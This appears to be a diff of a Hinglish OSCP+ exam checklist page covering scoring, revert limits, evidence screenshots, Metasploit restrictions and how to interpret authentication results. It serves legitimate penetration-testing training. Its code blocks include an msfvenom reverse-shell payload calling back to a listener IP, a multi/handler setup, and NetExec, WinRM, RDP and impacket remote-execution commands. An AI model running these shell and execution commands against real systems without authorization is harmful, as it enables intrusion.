@@ -1,15 +1,15 @@
-<h1>🔐 ULTIMATE OSCP METHODOLOGY CHECKLIST (POORI JAANCH-SOOCHI)</h1>
+<h1>🔐 ULTIMATE OSCP METHODOLOGY CHECKLIST</h1>
 <blockquote>
 <p><strong>Exam ka layout:</strong> <strong>Layer 1 = Exam Cockpit</strong>, <strong>Layer 2 = Full Reference</strong>, aur saath me ek reliability/compliance layer.<br/>
 Exam ke dauraan Cockpit se shuru karo aur search tags se jump karo; poore document ko seedha scroll mat karo.</p>
 </blockquote>
 <blockquote>
-<p><strong>Sirf exam ke samay ke liye OSCP/OSCP+ operating checklist — offline, version-aware aur evidence-driven.</strong><br/>Dabaav me tez faislon ke liye banayi gayi hai. Exam rules aakhiri baar OffSec ke official docs se check kiye gaye: <strong>24 Sep 2026</strong><br/><strong>EXAM-ONLY:</strong> study plans, quizzes, simulations, prohibited-tool workflows aur training commands jaan-boojhkar bahar rakhe gaye hain.</p>
+<p><strong>Sirf exam ke liye OSCP/OSCP+ checklist hai — offline, version-aware aur evidence-driven.</strong><br/>Pressure me jaldi faisla lene ke liye banayi gayi hai. Exam rules aakhiri baar OffSec ke official docs se check kiye gaye: <strong>24 Sep 2026</strong><br/><strong>EXAM-ONLY:</strong> study plans, quizzes, simulations, prohibited-tool workflows aur training commands jaan-boojh kar isme nahi rakhe gaye hain.</p>
 </blockquote>
 <hr/>
 <details id="ref-preface-one-screen" open>
-<summary>📌 Preface — ek screen: ye padho, phir ek samay par ek section kholo</summary>
-<p>Ye file kabhi pehle faisle se pehle text ki ek deewaar hua karti thi. Ab ye ek screen ki orientation aur collapsed sections hai — kuch bhi delete nahi hua, neeche sab kuch ab bhi yahin hai.</p>
+<summary>📌 Preface — pehle ye ek screen padho, phir ek-ek section kholo</summary>
+<p>Pehle ye file shuru me hi text ki deewaar jaisi thi. Ab shuru me sirf ek screen hai, baaki sections collapsed hain — kuch delete nahi hua, sab kuch neeche ab bhi hai.</p>
 <ul>
 <li><strong>Shuruaat:</strong> <a href="#ref-exam-format-structure-scoring-time">Exam format</a> (structure, scoring, samay) — target ko chhoone se pehle jaan lo ki kya count hota hai.</li>
 <li><strong>Rules:</strong> <a href="#ref-2026-exam-rules-read-before-using-any-tool">2026 exam rules</a> — koi bhi tool use karne se pehle padho; prohibited items aur Metasploit one-target lock yahin hain.</li>
@@ -21,7 +21,7 @@ Exam ke dauraan Cockpit se shuru karo aur search tags se jump karo; poore docume
 </details>
 <details id="ref-exam-format-structure-scoring-time">
 <summary>📐 Exam format — structure, scoring, samay</summary>
-<p><strong>Yahan laya gaya (29 Nov 2026, roast #239):</strong> exam-format aur scoring ka content pehle “READ THIS FIRST” ke andar rehta tha. Ab iska apna section hai taaki preface ek screen ka rahe. 1 Dec 2026 se scaled scoring: 400/500 par pass — neeche wale block ke combinations sirf Dec 2026 se pehle ke raw-point hisaab hain; har machine attempt karo aur report submit karo. Exam Control Panel aur current OffSec Exam Guide hamesha is file se upar rehte hain.</p>
+<p><strong>Yahan shift kiya gaya (29 Nov 2026, roast #239):</strong> exam-format aur scoring ka content pehle “READ THIS FIRST” ke andar tha. Ab iska alag section hai, taaki preface ek hi screen par rahe. 1 Dec 2026 se scaled scoring: 400/500 par pass — neeche wale block ke combinations sirf Dec 2026 se pehle ke raw-point hisaab hain; har machine attempt karo aur report submit karo. Exam Control Panel aur latest OffSec Exam Guide ko is file se upar rakho — wahi final hain.</p>
 <pre class="ref-code"><code class="language-text">EXAM KA STRUCTURE (OffSec guide 24 Sep 2026 ko check ki gayi)
 
 3 stand-alone machines = kul 60 pts
@@ -51,28 +51,28 @@ SAMAY:
 </code></pre>
 </details>
 <details id="ref-v19-target-handoff-access-truth-layer">
-<summary>↩ TARGET HANDOFF + ACCESS KI SACCHAI WALI LAYER</summary>
-<p><strong>Kyun:</strong> target rotation tab fail hota hai jab wapas aane ki shart sirf yaad me ho; Windows/AD faisle tab fail hote hain jab authentication ko authorization, command execution, interactive shell ya admin samajh liya jaye.</p>
+<summary>↩ TARGET HANDOFF + ACCESS ASAL ME KITNA HAI</summary>
+<p><strong>Kyun:</strong> target badalna tab fail hota hai jab wapas kab aana hai, ye sirf yaad me ho; Windows/AD me galti tab hoti hai jab authentication ko hi authorization, command execution, interactive shell ya admin samajh liya jaye.</p>
 <h3>Chhah-line resume / park packet</h3>
 <ol>
-<li><strong>Current access / identity:</strong> exact user, host aur channel; jab admin prove na hua ho to saaf kaho.</li>
-<li><strong>Sabse mazboot evidence:</strong> ek pakki observation jisne target model badal diya.</li>
-<li><strong>Exact hypothesis:</strong> kyunki maine X dekha, shayad main Y kar sakoon.</li>
+<li><strong>Current access / identity:</strong> exact user, host aur channel; admin prove nahi hua hai to saaf likho.</li>
+<li><strong>Sabse mazboot evidence:</strong> ek pakki observation jisne target ke baare me tumhari samajh badal di.</li>
+<li><strong>Exact hypothesis:</strong> Maine X dekha hai, isliye shayad Y kar sakta hoon.</li>
 <li><strong>Chhooti hui prerequisite:</strong> woh ek right, route, build, configuration ya trigger jo ab bhi chahiye.</li>
-<li><strong>Agli faisla-kun command:</strong> ek command jo hypothesis ko pakka ya rad kar de.</li>
-<li><strong>Re-entry / recovery:</strong> wapas aane ke liye chahiye exact shell, tunnel, listener, route ya foothold.</li>
+<li><strong>Agli faisla-kun command:</strong> ek command jo hypothesis ko sahi ya galat saabit kar de.</li>
+<li><strong>Re-entry / recovery:</strong> wapas aane ke liye exact shell, tunnel, listener, route ya foothold chahiye.</li>
 </ol>
-<p>Park karne se pehle saare chhah fields poore karo. Target view jab target park karta hai to evidence timer rok deta hai. Sirf credential labels ya environment-variable names use karo; aam password/hash/ticket/private-key patterns is packet se blocked hain. Revert ke baad, jab tak live access dobara na ban jaye, packet aur recorded protocol outcomes ko purana (stale) samjho.</p>
-<h3>Authentication-se-access tak ki seedhi</h3>
+<p>Park karne se pehle saare chhah fields poore karo. Target park karte hi target view evidence timer rok deta hai. Sirf credential labels ya environment-variable names use karo; aam password/hash/ticket/private-key patterns is packet se blocked hain. Revert ke baad jab tak live access dobara na mile, packet aur purane protocol results ko stale samjho.</p>
+<h3>Authentication se access tak — step by step</h3>
 <table><thead><tr><th>Natija</th><th>Ye kya prove karta hai</th><th>Agla</th></tr></thead><tbody>
 <tr><td>Test nahi hua</td><td>Kuch nahi</td><td>Ek exact-host request</td></tr>
-<tr><td>Transport / service fail</td><td>Route, port, hostname, TLS ya service ki dikkat</td><td>Credentials ko parakhne se pehle transport theek karo</td></tr>
-<tr><td>Authentication rejected</td><td>Ye exact koshish reject hui</td><td>Identity scope/format, DNS/time aur lockout check karo; ek baar dobara try karo</td></tr>
-<tr><td>Sirf authenticated</td><td>Protocol ne identity accept ki</td><td>Ek read/query/session action prove karo; admin ka daava mat karo</td></tr>
-<tr><td>Resource / data access</td><td>Ek specific object, share, query ya database padha ja sakta hai</td><td>Exact object/path/rights likho aur uske evidence ka peecha karo</td></tr>
-<tr><td>Command execution</td><td>Ek remote context me command chali</td><td>Token likho; jab zaroori ho to interactive session lo</td></tr>
-<tr><td>Interactive shell / session</td><td>Ek kaam ka live session maujood hai</td><td>Identity/groups/routes/listeners ka baseline lo; admin alag baat hai</td></tr>
-<tr><td>Privileged / admin control</td><td>Asardar privileged control prove hua</td><td>Original-path proof aur report evidence turant bank karo</td></tr></tbody></table>
+<tr><td>Transport / service fail</td><td>Route, port, hostname, TLS ya service ki dikkat</td><td>Credentials test karne se pehle transport theek karo</td></tr>
+<tr><td>Authentication rejected</td><td>Sirf ye wali koshish reject hui hai</td><td>Identity scope/format, DNS/time aur lockout check karo; ek baar dobara try karo</td></tr>
+<tr><td>Sirf authenticated</td><td>Protocol ne identity accept ki</td><td>Ek read/query/session action karke dikhao; admin hone ka daava mat karo</td></tr>
+<tr><td>Resource / data access</td><td>Ek specific object, share, query ya database padha ja sakta hai</td><td>Exact object/path/rights likho aur usi ka evidence ikattha karo</td></tr>
+<tr><td>Command execution</td><td>Ek remote context me command chali</td><td>Token note karo; zaroorat ho to interactive session lo</td></tr>
+<tr><td>Interactive shell / session</td><td>Ek kaam karta hua live session hai</td><td>Identity/groups/routes/listeners ka baseline lo; admin alag baat hai</td></tr>
+<tr><td>Privileged / admin control</td><td>Privileged control asal me prove ho gaya</td><td>Original-path proof aur report evidence turant bank karo</td></tr></tbody></table>
 <p><strong>NetExec ko samajhna:</strong> <code>[+]</code> accepted authentication hai, automatic admin nahi. Upstream <code>Pwn3d!</code> ko har protocol ke hisaab se document karta hai—SMB/WMI aam taur par local-administrator capability dikhate hain, jabki WinRM/RDP kam se kam execution dikhate hain. Asal token aur exact action validate karo. Command execution apne aap interactive proof shell nahi hota.</p>
 <pre class="ref-code"><code class="language-bash"># Ek target + ek current principal. Syntax ke liye installed -h/--help hi authority hai.
 nxc smb "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
@@ -90,27 +90,27 @@ xfreerdp /v:"$TARGET" /u:"$AUTH_USER" /d:"$DOMAIN" /p:"$AUTH_PASS" /cert:ignore 
 impacket-mssqlclient "$DOMAIN/$AUTH_USER@$TARGET" -windows-auth  # password poochha jayega
 impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET" "whoami /all"  # password poochha jayega
 </code></pre>
-<p>Is ladder ko kabhi andha-dhundh spray me mat badlo. Pehle se exposed dikhi services ko pasand karo aur har result ko agla exact test chunne do.</p>
+<p>Is ladder ko andha-dhundh spray me mat badlo. Jo services pehle se exposed dikh rahi hain, unse shuru karo, aur har result ke hisaab se agla exact test chuno.</p>
 </details>
 <details id="ref-read-this-first-2026-oscp-exam-operating-system">
 <summary>★ PEHLE YE PADHO — 2026 OSCP+ EXAM OPERATING SYSTEM</summary>
 <p><code>[WORKFLOW:LOOP]</code></p>
-<p>Exam structure, scoring aur samay ab upar wale dedicated <a href="#ref-exam-format-structure-scoring-time">Exam format</a> section me hain — ye section operating rules rakhta hai.</p>
+<p>Exam structure, scoring aur samay ab upar wale dedicated <a href="#ref-exam-format-structure-scoring-time">Exam format</a> section me hain — is section me operating rules hain.</p>
 
-<h3>Dabaav Me Kaam Aane Wale 10 Rules</h3>
+<h3>Pressure Me Kaam Aane Wale 10 Rules</h3>
 <ol>
-<li><strong>Enumeration tabhi progress hai jab tum output padho.</strong> Dus tools chalakar unki findings ko nazarandaaz mat karo.</li>
-<li><strong>Fixed "AD first" ya "standalone first" strategy par mat jamo.</strong> Shuruaati sweep ke baad, sabse mazboot evidence wale raaste par hamla karo.</li>
-<li><strong>20–30 minute ki evidence clock use karo.</strong> Agar koi naya port, credential, file, privilege, hypothesis ya validated vulnerability nahi hai, to rotate karo.</li>
-<li><strong>Har credential ek nayi attack surface hai.</strong> Use turant saari sahi in-scope services par test karo.</li>
-<li><strong>Har naya shell ek naya enumeration phase hai.</strong> Users, privileges, services, internal ports, routes, credentials, scheduled jobs aur AD relationships dobara chalao.</li>
+<li><strong>Enumeration tabhi progress hai jab tum output padho.</strong> Dus tools chala kar unki findings ignore mat karo.</li>
+<li><strong>Fixed "AD first" ya "standalone first" strategy par ade mat raho.</strong> Pehle sweep ke baad usi raaste par jao jahan evidence sabse mazboot hai.</li>
+<li><strong>20–30 minute ki evidence clock use karo.</strong> Agar naya port, credential, file, privilege, hypothesis ya validated vulnerability — kuch bhi naya nahi mila, to target badal lo.</li>
+<li><strong>Har credential ek nayi attack surface hai.</strong> Use turant un saari in-scope services par test karo jahan wo chal sakta hai.</li>
+<li><strong>Har naya shell ek naya enumeration phase hai.</strong> Users, privileges, services, internal ports, routes, credentials, scheduled jobs aur AD relationships dobara check karo.</li>
 <li><strong>Points turant bank karo.</strong> Jaise hi flag mile, official proof screenshot lo aur control panel me flag submit karo.</li>
-<li><strong>Agar evidence invalid hai to passing score kaam ka nahi.</strong> Documentation exploitation ka hissa hai.</li>
-<li><strong>Tunnel vision todo.</strong> Haal ke 2026 passers baar-baar batate hain ki chhote breaks ne woh raaste dikha diye jo ek hi machine ko ghoorte hue chhoot gaye the.</li>
-<li><strong>Exotic CVE ke bajaye validated simple raasta pasand karo.</strong> Exact versions, configuration aur prerequisites mayne rakhte hain.</li>
+<li><strong>Evidence invalid hai to passing score ka koi matlab nahi.</strong> Documentation exploitation ka hissa hai.</li>
+<li><strong>Tunnel vision todo.</strong> 2026 me pass hue log baar-baar kehte hain ki chhote breaks me wo raaste dikhe jo ek hi machine ko ghoorte rehne par chhoot gaye the.</li>
+<li><strong>Exotic CVE ke bajaye pehle validated simple raasta try karo.</strong> Exact version, configuration aur prerequisites hi asal me matter karte hain.</li>
 <li><strong>Tumhare notes bina AI ke kaam karne chahiye.</strong> Exam aur reporting phase dono ke dauraan AI/LLM chatbots mana hain.</li>
 </ol>
-<h3>Attack Priority — Badalti Hui, Zid Nahi</h3>
+<h3>Attack Priority — Evidence Ke Saath Badlo, Zid Mat Karo</h3>
 <pre class="ref-code"><code class="language-text">SAARE TARGETS KI PEHLI ENUMERATION
               ↓
       KIS TARGET PAR SABSE
@@ -132,7 +132,7 @@ impacket-wmiexec "$DOMAIN/$AUTH_USER@$TARGET" "whoami /all"  # password poochha 
   PHIR SE DEKHO: kis machine par sabse mazboot bacha hua saboot hai?
   (har machine attempt karo; raw total pass ki guarantee nahi hai)
 </code></pre>
-<h3>"New Evidence" Kya Maana Jata Hai?</h3>
+<h3>"New Evidence" Matlab Kya?</h3>
 <pre class="ref-code"><code class="language-text">naya credential
 naya reachable host/port
 naya virtual host
@@ -145,7 +145,7 @@ kaam karta file-read / command execution primitive
 naya privilege / token / capability
 naya application source/config/backup
 </code></pre>
-<p>Agar 20–30 minute tak inme se kuch nahi badla, to tum shayad aage badhne ke bajaye ek hi hypothesis dohra rahe ho.</p>
+<p>20–30 minute me inme se kuch nahi badla, to tum aage badhne ke bajaye wahi ek hypothesis dohra rahe ho.</p>
 </details>
 <details id="ref-bank-points-90-second-closure-gate">
 <summary>💰 Points bank karo — 90-second closure gate</summary>
@@ -154,25 +154,25 @@ naya application source/config/backup
 <ol>
 <li><strong>Interactive target shell</strong> me raho. PowerShell Core / PSSession count hota hai.</li>
 <li><code>cat</code> ya <code>type</code> se flag ko uske <strong>original absolute path</strong> se padho; downloaded, copied ya web-shell me dikhe flag ko proof mat banao.</li>
-<li>Poora flag aur <code>ip addr</code>, <code>ifconfig</code> ya <code>ipconfig</code> se target IP, dono ko ek hi padhne layak screenshot me saath rakho.</li>
-<li>Exact value exam control panel me <strong>attack window khatm hone se pehle</strong> submit karo. Panel sahi hone ki jaanch nahi karta, isliye khud compare karo.</li>
-<li>Screenshot ko <code>&lt;host-or-IP&gt;-&lt;local-or-proof&gt;-original-path.png</code> naam se save karo; jab shell uplabdh hai tabhi exact path, commands, output, public-exploit URL aur har code change likh lo.</li>
-<li>Closure complete mark karo aur agla action likho. Agar thakaan badh rahi hai to ab 5–10 minute ka break lo—point bank hone se pehle kabhi nahi.</li>
+<li>Poora flag aur <code>ip addr</code>, <code>ifconfig</code> ya <code>ipconfig</code> se target IP, dono ek hi saaf padhne layak screenshot me saath rakho.</li>
+<li>Exact value exam control panel me <strong>attack window khatm hone se pehle</strong> submit karo. Panel ye check nahi karta ki value sahi hai, isliye khud compare karo.</li>
+<li>Screenshot ko <code>&lt;host-or-IP&gt;-&lt;local-or-proof&gt;-original-path.png</code> naam se save karo; shell hai tabhi exact path, commands, output, public-exploit URL aur har code change likh lo.</li>
+<li>Closure complete mark karo aur agla action likho. Thakaan badh rahi hai to ab 5–10 minute ka break lo — lekin points bank karne se pehle bilkul nahi.</li>
 </ol>
-<p><strong>AD steps ke liye:</strong> control panel me dikha objective + use haasil karne wali command/output ka screenshot lo, value submit karo, aur likho ki ye 10/10/20 steps me se kaunsa tha — AD objectives control-panel steps hain, <code>local.txt</code>/<code>proof.txt</code> files nahi.</p>
+<p><strong>AD steps ke liye:</strong> control panel me dikhe objective aur use poora karne wali command/output ka screenshot lo, value submit karo, aur likho ki ye 10/10/20 steps me se kaunsa tha — AD objectives control-panel steps hain, <code>local.txt</code>/<code>proof.txt</code> files nahi.</p>
 <pre class="ref-code"><code class="language-text">INTERACTIVE SHELL → ASLI PATH → EK SCREENSHOT ME IP + FLAG
                   → CONTROL-PANEL SUBMISSION → DOBARA KAR SAKNE WALE NOTES
                   → SIRF TABHI AAGE BADHO / REVERT KARO / TODO</code></pre>
-<p><strong>Jab tum har chhooi hui machine par points bank kar lo (ya attack time ke 2 ghante bache hon, jo pehle ho):</strong> nayi exploitation itni der roko ki har counted target, flag submission aur evidence packet audit ho jaye.</p>
+<p><strong>Jab tum har chhooi hui machine par points bank kar lo (ya attack time ke 2 ghante bache hon, jo pehle ho):</strong> nayi exploitation rok kar har counted target, flag submission aur evidence packet audit kar lo.</p>
 </details>
 <details id="ref-technical-incident-revert-gate">
-<summary>🛟 Technical-incident / revert gate (takneeki dikkat / revert ka darwaza)</summary>
+<summary>🛟 Technical-incident / revert gate (technical dikkat / revert se pehle check)</summary>
 <p><code>[EXAM:INCIDENT] [STATE:STALE]</code></p>
 <ul>
-<li>Target ko toota kehne se pehle VPN interface, route, jahan zaroori ho DNS/time, packet flow, exact target aur ek minimal known-good request verify karo.</li>
-<li>OffSec Exam Guide ek revert limit rakhta hai (24-revert bank, ek baar reset — 24 Sep 2026 ko check kiya). Revert karne se pehle Exam Control Panel me current limit verify karo — number badal sakta hai. Kya dobara banana padega ye likho, revert ek baar click karo aur intezaar karo.</li>
-<li>Revert target-side changes ko khatm kar deta hai. Jab tak dobara validate na ho, purane shells, tunnels, uploads, services/tasks aur temporary sessions ko stale samjho.</li>
-<li>Infrastructure ki dikkaton ke liye timestamps aur symptoms likho aur turant proctor se sampark karo; support objective ke hints nahi de sakta.</li>
+<li>Target ko kharab maan lene se pehle VPN interface, route, jahan zaroori ho DNS/time, packet flow, exact target aur ek minimal known-good request verify karo.</li>
+<li>OffSec Exam Guide ek revert limit rakhta hai (24-revert bank, ek baar reset — 24 Sep 2026 ko check kiya). Revert karne se pehle Exam Control Panel me current limit verify karo — number badal sakta hai. Dobara kya-kya banana padega, ye likho. Phir revert ek hi baar click karo aur wait karo.</li>
+<li>Revert se target-side saare changes khatm ho jate hain. Dobara validate kiye bina purane shells, tunnels, uploads, services/tasks aur temporary sessions ko stale samjho.</li>
+<li>Infrastructure ki dikkat ho to timestamps aur symptoms likho aur turant proctor ko batao; support objective ke hints nahi dega.</li>
 </ul>
 </details>
 <details id="ref-mutation-rollback-gate">
@@ -180,11 +180,11 @@ naya application source/config/backup
 <p><code>[STATE:MUTATION] [REQ:SAFE_RECOVERY] [REQ:TRIGGER]</code></p>
 <ol>
 <li><strong>Control aur trigger prove karo:</strong> exact principal, permission, privileged consumer aur execution/read event.</li>
-<li><strong>Original state pakdo:</strong> path/object, owner, mode/ACL, hash, content, service/task configuration ya attribute value.</li>
-<li><strong>Access aur evidence bachaao:</strong> kamaye flags bank karo, shell rakho aur re-entry path likho; secret-field-free recovery snapshot banao.</li>
-<li><strong>Sabse chhota reversible change karo</strong> jo primitive prove kare.</li>
+<li><strong>Original state note karo:</strong> path/object, owner, mode/ACL, hash, content, service/task configuration ya attribute value.</li>
+<li><strong>Access aur evidence bachao:</strong> mile hue flags bank karo, shell rakho aur re-entry path likho; secret-field-free recovery snapshot banao.</li>
+<li><strong>Sabse chhota reversible change karo</strong> jo primitive ko prove kare.</li>
 <li><strong>Execution se pehle rollback likho:</strong> restore command, backup path, privilege aur trigger/restart sequence.</li>
-<li><strong>Validate karo aur likho:</strong> command, result, usse mili identity aur badla hua object; jab practical ho to restore karo aur revert ke baad dobara validate karo.</li>
+<li><strong>Validate karo aur likho:</strong> command, result, usse mili identity aur badla hua object likho; ho sake to restore karo, aur revert ke baad dobara validate karo.</li>
 </ol>
 <pre class="ref-code"><code class="language-text">ASLI PADHO → BACK UP / HASH KARO → ROLLBACK LIKHO → SABSE KAM BADLAV
               → EK BAAR TRIGGER KARO → VERIFY KARO → RECORD KARO → RESTORE / PHIR VALIDATE KARO</code></pre>
@@ -192,7 +192,7 @@ naya application source/config/backup
 <details id="ref-2026-exam-rules-read-before-using-any-tool">
 <summary>🚫 2026 EXAM RULES — KOI BHI TOOL USE KARNE SE PEHLE PADHO</summary>
 <blockquote>
-<p><strong>Ye block baaki notes ki purani aadaton se upar hai.</strong>
+<p><strong>Is block ko baaki notes ki purani aadaton se upar rakho — pehle ye follow karo.</strong>
 24 Sep 2026 ko OffSec OSCP+ Exam Guide aur FAQ se check kiya gaya.</p>
 </blockquote>
 <h3>OSCP+ exam me mana hai</h3>
@@ -204,7 +204,7 @@ Commercial offensive tools/services, jaise Burp Pro / Metasploit Pro
 Exam ke dauraan AI/LLM chatbots
 Reporting phase ke dauraan AI/LLM chatbots
 </code></pre>
-<h3>Metasploit pabandi — mahatvapurna</h3>
+<h3>Metasploit pabandi — zaroor padho</h3>
 <pre class="ref-code"><code class="language-text">Auxiliary modules  ┐
 Exploit modules    ├─ kul EK target machine
 Post modules       │
@@ -223,16 +223,16 @@ Saare targets par allowed hai:
 Meterpreter khud usi ek chune hue target tak seemit rehta hai.
 </code></pre>
 <h3>msfvenom -p, normal shell vs Meterpreter — OSCP faisla aur handler matching</h3>
-<p><strong>Mahatvapurna:</strong> <code>-p</code> ka matlab <code>msfvenom</code> me <strong>payload</strong> hai, Meterpreter nahi. <code>-f exe</code> executable output format chunta hai; <code>-o shell.exe</code> output file chunta hai. EXE banane se listener <strong>nahi</strong> chalta aur session nahi khulta. <code>msfconsole -q</code> sirf console ko chup-chaap (bina banner ke) shuru karta hai.</p>
-<p><strong>Default OSCP chunav:</strong> manual enumeration, evidence ikattha karne aur privilege escalation ke liye normal command shell use karo. Meterpreter Metasploit features deta hai, jaise built-in upload/download, process interactions aur compatible post modules, lekin ye <strong>ek chuni hui exam target machine tak seemit hai</strong>. Rule <em>ek machine ka hai, ek session ka nahi</em>: usi machine par kai uses/sessions allowed hain. Fail hui restricted koshish bhi tumhara one-machine chunav lock kar deti hai; Meterpreter ya Metasploit Auxiliary/Exploit/Post dusri machine par kabhi mat try karo.</p>
+<p><strong>Zaroori baat:</strong> <code>-p</code> ka matlab <code>msfvenom</code> me <strong>payload</strong> hai, Meterpreter nahi. <code>-f exe</code> executable ka output format select karta hai; <code>-o shell.exe</code> output file select karta hai. EXE banane se listener <strong>nahi</strong> chalta aur session nahi khulta. <code>msfconsole -q</code> sirf console ko bina banner ke (quiet mode me) shuru karta hai.</p>
+<p><strong>Default OSCP chunav:</strong> manual enumeration, evidence ikattha karne aur privilege escalation ke liye normal command shell use karo. Meterpreter Metasploit features deta hai, jaise built-in upload/download, process interactions aur compatible post modules, lekin ye <strong>sirf ek chuni hui exam target machine par hi allowed hai</strong>. Rule <em>ek machine ke liye hai, ek session ke liye nahi</em>: usi machine par kai uses/sessions allowed hain. Restricted koshish fail ho jaye, tab bhi tumhari one-machine choice lock ho jati hai; Meterpreter ya Metasploit Auxiliary/Exploit/Post dusri machine par kabhi mat try karo.</p>
 <table><thead><tr><th>Windows command-shell payload</th><th>Session / staging</th><th>OSCP salah</th></tr></thead><tbody>
 <tr><td><code>windows/shell_reverse_tcp</code></td><td>Normal command shell, stageless</td><td><strong>Pasandeeda default</strong>; aam Windows reverse shells ke liye pehle yahi use karo</td></tr>
-<tr><td><code>windows/x64/shell_reverse_tcp</code></td><td>Normal x64 command shell, stageless</td><td>Jab saaf taur par zaroori ho tab architecture-specific vikalp</td></tr>
+<tr><td><code>windows/x64/shell_reverse_tcp</code></td><td>Normal x64 command shell, stageless</td><td>Sirf tab, jab architecture-specific payload sach me zaroori ho</td></tr>
 <tr><td><code>windows/x64/shell/reverse_tcp</code></td><td>Normal command shell, staged</td><td>Handler me yahi exact staged naam match karo</td></tr>
 <tr><td><code>windows/x64/meterpreter/reverse_tcp</code></td><td>Meterpreter, staged</td><td><strong>Sirf ek chune hue target par</strong></td></tr>
 <tr><td><code>windows/x64/meterpreter_reverse_tcp</code></td><td>Meterpreter, stageless</td><td><strong>Sirf ek chune hue target par</strong></td></tr>
 </tbody></table>
-<h4>Sifarish: normal shell (Meterpreter nahi; authorized lab ya permitted exam targets)</h4>
+<h4>Salah: normal shell (Meterpreter nahi; authorized lab ya permitted exam targets)</h4>
 <pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Kali terminal: LHOST ki jagah apna reachable tun0/VPN callback IP rakho.
 msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f exe -o shell.exe
 # Dusre terminal me: msfconsole -q
@@ -257,8 +257,8 @@ set ExitOnSession false
 run -j
 jobs -l
 sessions -l</code></pre>
-<p><strong>Architecture note:</strong> aam Windows command-shell payload ke taur par <code>windows/shell_reverse_tcp</code> pasand karo. Ye x86 payload hai aur jab target ijazat de to 64-bit Windows par WOW64 ke neeche chal sakta hai. <code>windows/x64/shell_reverse_tcp</code> sirf tab use karo jab tumhe khaas taur par x64 payload chahiye ho. Handler ko generated payload se exact match karna chahiye. <strong>Payload matching lazmi hai:</strong> <code>windows/x64/meterpreter/reverse_tcp</code> ke roop me bani file ko <strong>nahi</strong> chalana chahiye <code>windows/shell_reverse_tcp</code> handler ke saath. Architecture, staged/stageless naam, <code>LHOST</code> aur <code>LPORT</code> bhi match karo. Meterpreter callback ke <code>nc</code> ya normal-shell handler se kaam karne ki ummeed mat karo.</p>
-<h4>Koi session nahi / session khulta hai phir turant band ho jata hai — tez checks</h4>
+<p><strong>Architecture note:</strong> aam Windows command-shell payload ke liye <code>windows/shell_reverse_tcp</code> use karo. Ye x86 payload hai aur 64-bit Windows par WOW64 ke through chal sakta hai, agar target allow kare. <code>windows/x64/shell_reverse_tcp</code> sirf tab use karo jab tumhe khaas taur par x64 payload chahiye ho. Handler ko generated payload se exact match karna chahiye. <strong>Payload match karna zaroori hai:</strong> <code>windows/x64/meterpreter/reverse_tcp</code> se bani file ko <strong>nahi</strong> chalana chahiye <code>windows/shell_reverse_tcp</code> handler ke saath. Architecture, staged/stageless naam, <code>LHOST</code> aur <code>LPORT</code> bhi match karo. Meterpreter callback ke <code>nc</code> ya normal-shell handler se kaam karega, ye mat samjho.</p>
+<h4>Session nahi khula / khulte hi band ho gaya — jaldi wale checks</h4>
 <pre class="ref-code" data-copy-plain="true"><code class="language-text">1. msfvenom sirf payload file BANATA hai; use execute nahi karta.
 2. Handler PAYLOAD must equal the msfvenom -p payload (including / versus _).
 3. Handler ke LHOST/LPORT payload callback se match karein; tun0 address verify karo.
@@ -272,9 +272,9 @@ sessions -l</code></pre>
    ye kisi ek shell ko zinda NAHI rakhta.
 9. Agar port 445 use kar rahe ho, to local SMB listener conflict check karo: sudo ss -lntp | grep ':445'
 10. Execution aur errors confirm karne ke liye target ke console/process aur security logs dekho.</code></pre>
-<p><strong>OffSec policy (apne exam se pehle verify karo):</strong> <code>msfvenom</code> aur <code>exploit/multi/handler</code> saari target machines par use ho sakte hain, <em>sivaay</em> iske ki Meterpreter payload one-target-only hai. Metasploit Auxiliary/Exploit/Post modules bhi one-target-only hain, <code>check</code> use karne par bhi; Metasploit pivoting allowed nahi hai. <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer">Official OSCP+ Exam Guide ↗</a> · <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ" target="_blank" rel="noopener noreferrer">OSCP+ Exam FAQ ↗</a>. 2026-10-20 ko review kiya. OffSec help ne automated HEAD check ko 403 diya — 29 Nov 2026 ko page fetch se zinda verify hua; 12-online-resources.html dekho.</p>
+<p><strong>OffSec policy (apne exam se pehle verify karo):</strong> <code>msfvenom</code> aur <code>exploit/multi/handler</code> saari target machines par use ho sakte hain, <em>sivaay</em> bas Meterpreter payload sirf ek target par allowed hai. Metasploit Auxiliary/Exploit/Post modules bhi one-target-only hain, <code>check</code> use karne par bhi; Metasploit pivoting allowed nahi hai. <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide" target="_blank" rel="noopener noreferrer">Official OSCP+ Exam Guide ↗</a> · <a data-pre-exam-only href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ" target="_blank" rel="noopener noreferrer">OSCP+ Exam FAQ ↗</a>. 2026-10-20 ko review kiya. OffSec help ne automated HEAD check ko 403 diya — 29 Nov 2026 ko page fetch karke check kiya gaya ki link live hai; 12-online-resources.html dekho.</p>
 <h3>Metasploit multi/handler — listener chalta rakho (ExitOnSession + run -j)</h3>
-<p><strong>Iske liye use karo:</strong> aisa reverse-shell payload jo ek se zyada baar call back kar sakta hai (maslan reconnect hone ke baad), usi handler ko restart kiye bina. Ye commands <strong>msfconsole ke andar</strong> ki hain, Kali Bash prompt ki nahi. <code>run -j</code> handler ko background job ki tarah chalata hai; <code>set ExitOnSession false</code> session connect hone ke baad bhi use sunta rakhta hai. Dono me se koi option upar wali OSCP pabandiyan nahi badalta.</p>
+<p><strong>Iske liye use karo:</strong> Tab use karo jab reverse-shell payload ek se zyada baar call back kar sakta ho (jaise reconnect ke baad) aur tum handler restart nahi karna chahte. Ye commands <strong>msfconsole ke andar</strong> ki hain, Kali Bash prompt ki nahi. <code>run -j</code> handler ko background job ki tarah chalata hai; <code>set ExitOnSession false</code> session connect hone ke baad bhi handler ko listening rakhta hai. In dono options se upar wali OSCP pabandiyan nahi badalti.</p>
 <pre class="ref-code"><code class="language-text"># Alag Kali terminal me msfconsole -q shuru karo, phir:
 use exploit/multi/handler
 set PAYLOAD linux/x64/shell_reverse_tcp
@@ -291,24 +291,24 @@ sessions -i 1
 # Session ke background command se msfconsole par wapas aao,
